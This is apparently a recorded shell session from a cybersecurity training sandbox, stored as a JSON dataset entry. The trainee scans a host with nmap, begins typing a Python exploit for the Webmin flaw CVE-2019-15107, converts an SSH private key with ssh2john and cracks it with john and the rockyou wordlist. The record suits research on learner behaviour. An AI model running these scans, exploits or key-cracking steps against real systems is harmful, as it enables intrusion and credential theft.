@@ -1,0 +1,380 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-651-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651647598.145,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap --help",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap 172.18.1.5",
+   "t_start": 14.960000038146973,
+   "t_enter": 14.960000038146973,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap 172.18.1.5",
+   "t_start": 61.63100004196167,
+   "t_enter": 61.63100004196167,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 200.24300003051758,
+   "t_enter": 200.24300003051758,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "python",
+   "t_start": 758.2330000400543,
+   "t_enter": 758.2330000400543,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "python -v",
+   "t_start": 777.7550001144409,
+   "t_enter": 777.7550001144409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "clean",
+   "t_start": 783.0610001087189,
+   "t_enter": 783.0610001087189,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "ls",
+   "t_start": 825.3870000839233,
+   "t_enter": 825.3870000839233,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ls -a",
+   "t_start": 843.0009999275208,
+   "t_enter": 843.0009999275208,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cat ssh2john.py",
+   "t_start": 850.6909999847412,
+   "t_enter": 850.6909999847412,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nano cve.py",
+   "t_start": 984.4590001106262,
+   "t_enter": 984.4590001106262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "import requests",
+   "t_start": 1000.9110000133514,
+   "t_enter": 1000.9110000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "import requests",
+   "t_start": 1000.9479999542236,
+   "t_enter": 1000.9479999542236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "import re",
+   "t_start": 1001.0680000782013,
+   "t_enter": 1001.0680000782013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "import re",
+   "t_start": 1001.1100001335144,
+   "t_enter": 1001.1100001335144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "import requests.packages.urllib3",
+   "t_start": 1001.2490000724792,
+   "t_enter": 1001.2490000724792,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "import requests.packages.urllib3",
+   "t_start": 1001.3029999732971,
+   "t_enter": 1001.3029999732971,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.3840000629425,
+   "t_enter": 1001.3840000629425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.4279999732971,
+   "t_enter": 1001.4279999732971,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.4739999771118,
+   "t_enter": 1001.4739999771118,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.518000125885,
+   "t_enter": 1001.518000125885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.5620000362396,
+   "t_enter": 1001.5620000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "requests.packages.urllib3.disable_warnings()\\n\\nimport sys",
+   "t_start": 1001.6059999465942,
+   "t_enter": 1001.6059999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "banner ='''\\n\\n _______           _______       _______  _______  __     _____       __    _______  __    _______  ______  \\n\\n(  ____ \\|\\     /|(  ____ \\     / ___   )(  __   )/  \\   / ___ \\     /  \\  (  ____ \\/  \\  (  __   )/ ___  \\ \\n\\n| (    \\/| )   ( || (    \\/     \\/   )  || (  )  |\\/) ) ( (   ) )    \\/) ) | (    \\/\\/) ) | (  )  |\\/   )  )\\n\\n| |      | |   | || (__             /   )| | /   |  | | ( (___) |      | | | (____    | | | | /   |    /  / \\n\\n| |      ( (   ) )|  __)          _/   / | (/ /) |  | |  \\____  |      | | (_____ \\   | | | (/ /) |   /  /  \\n\\n| |       \\ \\_/ / | (            /   _/  |   / | |  | |       ) |      | |       ) )  | | |   / | |  /  /   \\n\\n| (____/\\  \\   /  | (____/\\     (   (__/\\|  (__) |__) (_/\\____) )    __) (_/\\____) )__) (_|  (__) | /  /    \\n\\n(_______/   \\_/   (_______/_____\\_______/(_______)\\____/\\______/_____\\____/\\______/ \\____/(_______) \\_/     \\n\\n                          (_____)                              (_____)                                      \\n\\n                                     python By jas502n\\n\\n'''",
+   "t_start": 1002.460000038147,
+   "t_enter": 1002.460000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "banner ='''\\n\\n _______           _______       _______  _______  __     _____       __    _______  __    _______  ______  \\n\\n(  ____ \\|\\     /|(  ____ \\     / ___   )(  __   )/  \\   / ___ \\     /  \\  (  ____ \\/  \\  (  __   )/ ___  \\ \\n\\n| (    \\/| )   ( || (    \\/     \\/   )  || (  )  |\\/) ) ( (   ) )    \\/) ) | (    \\/\\/) ) | (  )  |\\/   )  )\\n\\n| |      | |   | || (__             /   )| | /   |  | | ( (___) |      | | | (____    | | | | /   |    /  / \\n\\n| |      ( (   ) )|  __)          _/   / | (/ /) |  | |  \\____  |      | | (_____ \\   | | | (/ /) |   /  /  \\n\\n| |       \\ \\_/ / | (            /   _/  |   / | |  | |       ) |      | |       ) )  | | |   / | |  /  /   \\n\\n| (____/\\  \\   /  | (____/\\     (   (__/\\|  (__) |__) (_/\\____) )    __) (_/\\____) )__) (_|  (__) | /  /    \\n\\n(_______/   \\_/   (_______/_____\\_______/(_______)\\____/\\______/_____\\____/\\______/ \\____/(_______) \\_/     \\n\\n                          (_____)                              (_____)                                      \\n\\n                                     python By jas502n\\n\\n'''",
+   "t_start": 1002.5050001144409,
+   "t_enter": 1002.5050001144409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "print banner",
+   "t_start": 1002.5569999217987,
+   "t_enter": 1002.5569999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "print banner",
+   "t_start": 1002.6040000915527,
+   "t_enter": 1002.6040000915527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "print banner",
+   "t_start": 1002.6489999294281,
+   "t_enter": 1002.6489999294281,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "print banner",
+   "t_start": 1002.694000005722,
+   "t_enter": 1002.694000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "def CVE_2019_15107(url, cmd):",
+   "t_start": 1002.8389999866486,
+   "t_enter": 1002.8389999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "def CVE_2019_15107(url, cmd):",
+   "t_start": 1002.8910000324249,
+   "t_enter": 1002.8910000324249,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "vuln_url = url + \"/password_change.cgi\"",
+   "t_start": 1003.0139999389648,
+   "t_enter": 1003.0139999389648,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "nano cve.py",
+   "t_start": 1075.5469999313354,
+   "t_enter": 1075.5469999313354,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "nano cve.py",
+   "t_start": 1111.7239999771118,
+   "t_enter": 1111.7239999771118,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "nano cve.py",
+   "t_start": 1228.8519999980927,
+   "t_enter": 1228.8519999980927,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "mfsconsole",
+   "t_start": 1330.8220000267029,
+   "t_enter": 1330.8220000267029,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "python3 ssh2john.py id_rsa > hash",
+   "t_start": 2854.3959999084473,
+   "t_enter": 2854.3959999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "ls",
+   "t_start": 2859.5360000133514,
+   "t_enter": 2859.5360000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "cat hash",
+   "t_start": 2868.1500000953674,
+   "t_enter": 2868.1500000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt hash",
+   "t_start": 2880.871999979019,
+   "t_enter": 2880.871999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt hash",
+   "t_start": 2887.8280000686646,
+   "t_enter": 2887.8280000686646,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
